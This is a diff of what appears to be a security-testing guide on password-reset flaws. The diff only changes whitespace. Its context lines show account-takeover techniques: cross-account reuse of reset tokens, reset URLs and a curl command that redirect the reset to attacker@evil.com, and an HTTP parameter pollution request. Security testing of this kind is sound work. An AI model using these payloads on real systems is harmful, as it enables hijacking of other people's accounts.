@@ -62,6 +62,7 @@ loginId=victim_user&email=victim@example.com&securityAnswer1=answer1&securityAns
 ```
 
 **Testing:**
+
 ```
 # 1. Map full reset flow — record every param at every step
 # 2. Check if user identifiers appear in later-step requests
@@ -149,6 +150,7 @@ Token validated for HMAC/expiry but not verified to belong to the current reset 
 6. Server resets **blocked** account's password
 
 **Cross-account reuse variant:**
+
 ```
 # Request reset for victim@example.com → capture T_victim
 # Initiate reset for attacker@example.com → intercept change request
@@ -164,6 +166,7 @@ https://target.example.com/resetpsswd/email=victim@example.com&token=aknajdnskvb
 ```
 
 **Attack flow:**
+
 ```
 # Modify email parameter to attacker-controlled address
 https://target.example.com/resetpsswd/email=attacker@evil.com&token=aknajdnskvbskfv34tr34nj3rrff33grjqw
@@ -183,6 +186,7 @@ curl -v "https://target.example.com/resetpsswd/email=attacker@evil.com&token=VAL
 ```
 
 **HTTP Parameter Pollution:**
+
 ```
 POST /resetpsswd HTTP/1.1
 Host: target.example.com
